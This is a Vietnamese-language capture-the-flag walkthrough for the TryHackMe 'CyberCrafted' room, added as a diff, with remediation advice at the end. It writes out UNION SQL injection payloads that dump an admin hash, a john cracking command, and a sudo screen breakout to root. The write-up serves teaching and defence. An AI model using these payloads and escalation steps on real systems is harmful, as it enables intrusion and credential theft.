@@ -1,0 +1,157 @@
+---
+title: 'CyberCrafted'
+description: 'Enum virtual-host dẫn tới UNION SQL injection dump hash admin; crack nó mở admin panel để lấy shell, và một lệnh screen được sudo bị phá ra để lên root.'
+date: 2026-03-31
+platform: tryhackme
+room: 'CyberCrafted'
+roomUrl: 'https://tryhackme.com/room/cybercrafted'
+difficulty: medium
+tags:
+  - 'web'
+  - 'sql-injection'
+  - 'mysql'
+  - 'password-cracking'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'sql injection'
+  - 'weak credentials'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+## **TryHackMe: CyberCrafted — vhost SQLi tới admin panel, rồi sudo screen để lên root**
+
+_Một walkthrough cho phòng "CyberCrafted" của TryHackMe: enum virtual-host phát hiện một subdomain store có UNION-based SQL injection dump được hash mật khẩu admin. Crack nó mở admin panel để lấy web shell, và bước cuối lợi dụng một lệnh_ _`screen`_ _được sudo — phá ra khỏi một console bị khóa để thành root shell._
+
+> CyberCrafted là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Mật khẩu admin đã crack và tất cả flag được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+`ffuf` tìm ra các vhost **admin**, **store**, **www** dưới `cybercrafted.thm` → `store.cybercrafted.thm/search.php` bị **UNION SQL injection** → enum tới bảng `webapp.admin` và dump `user` + `hash` của admin → crack hash và đăng nhập **admin panel**, nơi cho thực thi lệnh → reverse shell dưới web user → pivot sang một tài khoản local → user đó được phép chạy `sudo /usr/bin/screen -r cybercrafted`; `screen` chạy bằng root, và binding `Ctrl-a c` của nó sinh một window mới — một **root shell** trần trụi — ngay qua mặt console bị hạn chế.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+Ba dịch vụ, với chủ đề Minecraft xuyên suốt cả box:
+
+```text
+22/tcp     OpenSSH 7.6p1
+80/tcp     Apache 2.4.29  -> redirects to http://cybercrafted.thm/
+25565/tcp  Minecraft 1.7.2 server
+```
+
+Thêm `cybercrafted.thm` vào file hosts, rồi fuzz virtual host:
+
+```text
+ffuf -w subdomains-top1million-20000.txt -u http://cybercrafted.thm/ \
+     -H "Host: FUZZ.cybercrafted.thm" -fc 302
+# admin  (200)
+# store  (403)
+# www    (200)
+```
+
+### **Điểm yếu: một truy vấn tìm kiếm không tham số hóa**
+
+Subdomain `admin` phản chiếu text lỗi thẳng từ một tham số URL (một reflected XSS, nhưng không có nạn nhân để phish nên ở đây là rabbit hole). Đường vào thật nằm ở **store**: `store.cybercrafted.thm/search.php` đưa input người dùng vào truy vấn SQL mà không escape.
+
+<Callout type="insight">
+
+Một dấu nháy đơn trong ô tìm kiếm làm vỡ truy vấn — đó là dấu hiệu kinh điển. Từ đó một **UNION SELECT** biến tính năng tìm kiếm thành một primitive đọc trên toàn bộ database — version, schema, table, column, và cuối cùng là thông tin đăng nhập admin. Không cần công cụ; bốn cột và vài request làm bằng tay.
+
+</Callout>
+
+### **Bước 1 — UNION SQL injection trên** **`search.php`**
+
+Lần từng bước thủ công. Trước là số cột, rồi version MySQL và database hiện tại:
+
+```text
+5' union select 1,2,3,4 ;-- -                 # 4 columns reflected (2,3,4 printed)
+5' union select 1,@@version,3,4 ;-- -         # MySQL
+5' union select 1,database(),3,4 ;-- -        # webapp
+```
+
+Enum schema, rồi dump bảng admin:
+
+```text
+5' union select 1,group_concat(table_name),3,4 from information_schema.tables where table_schema='webapp' ;-- -
+# ... stock, admin
+5' union select 1,column_name,3,4 from information_schema.columns where table_name='admin' ;-- -
+# id, user, hash
+5' union select 1,id,user,hash from admin ;-- -
+# -> admin / <hash>
+```
+
+### **Bước 2 — crack hash, đăng nhập admin panel**
+
+Hash dump được crack bằng rockyou:
+
+```text
+john --wordlist=rockyou.txt admin_hash   # -> cracked (value redacted)
+```
+
+Đăng nhập admin panel với `admin` / `<redacted>` mở ra một giao diện quản trị có thể chạy lệnh — ta biến nó thành reverse shell dưới web user, rồi ổn định.
+
+### **Bước 3 — pivot sang một user local**
+
+Web user khá yếu; box có các tài khoản local (bao gồm một user tên `cybercrafted`, trùng tên box). Di chuyển ngang sang một user local — qua credential/tàn dư tìm thấy trên đĩa — cho ta một tài khoản có một luật sudo quan trọng. Trên đường đi, `/etc/crontab` cho thấy một job `tar` chạy bằng root (kiểu wildcard path) nhưng chỉ chạy vào ngày mùng 1 hàng tháng — một mồi nhử cạnh con đường privesc thật.
+
+### **Bước 4 — root qua break-out** **`sudo screen`**
+
+Luật sudo trông vô hại — nó chỉ re-attach vào một console quản lý Minecraft bị khóa:
+
+```text
+sudo -l
+# (root) /usr/bin/screen -r cybercrafted
+
+sudo /usr/bin/screen -r cybercrafted
+# lands in a restricted CLI ("help" lists only Minecraft commands)
+```
+
+`screen` đang chạy **bằng root**, và các tham số bắt buộc chỉ chọn session để attach — chúng không thể chặn chính các keybinding của screen. Binding `Ctrl-a c` của screen tạo một window mới _bên trong_ session root, và window đó là một shell bình thường:
+
+```text
+# inside the attached screen session, press:  Ctrl-a  then  c
+# a new window opens as root
+whoami    # root
+cat /root/root.txt   # THM{<redacted>}
+```
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — SQLi không cần xác thực dẫn tới root.** UNION injection là một thao tác đọc database từ xa, trước xác thực (\~**CVSS 3.1 9.1**, `AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N`) trao ra thông tin đăng nhập admin; admin panel sau đó cho thực thi mã, và luật `sudo screen` biến một user quyền thấp thẳng thành root. Một ô tìm kiếm inject được là vết nứt đầu tiên và quyết định.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Tham số hóa mọi truy vấn.** Dùng prepared statement / bound parameter trong `search.php`; không bao giờ nối chuỗi input vào SQL. Cấp cho DB user quyền tối thiểu.
+2. **Hash bằng một KDF hiện đại** (bcrypt/argon2) và áp mật khẩu mạnh — hash admin gục trước rockyou.
+3. **Đừng cấp** **`sudo screen`** **(hay tmux, vi, less, tar…).** Các công cụ tương tác đều có thể sinh shell; đây là các privesc GTFOBins kinh điển. Nếu operator thật sự cần một console, hãy bọc nó trong một công cụ chuyên dụng không sinh được shell.
+4. **Encode output phản chiếu** để diệt XSS, và giới hạn thông điệp lỗi để chúng không do kẻ tấn công kiểm soát.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Enum vhost trước trên một site có chủ đề.** Ứng dụng thú vị (`store`) là một virtual host, vô hình cho đến khi bạn fuzz header `Host`.
+- **UNION SQLi thủ công vừa nhanh vừa chính xác.** Đếm cột → version → schema → dump là một quy trình bốn request.
+- **`sudo`** **+ một chương trình tương tác gần như luôn là root.** Kiểm tra GTFOBins, nhưng cũng đọc manual của công cụ — binding tạo window của screen đi vòng qua toàn bộ các tham số "restricted".
+- **Không phải cron nào cũng là con đường.** Job `tar` ngày mùng 1 là thứ gây nhiễu; luật screen mới là cửa thật.
+
+Cảm ơn bạn đã đọc. CyberCrafted là một chuỗi web-to-root gọn gàng, nơi nước đi khéo nhất lại đơn giản nhất: một khi `screen` chạy bằng root, một tổ hợp hai phím là đủ để bỏ lại cái sandbox phía sau.
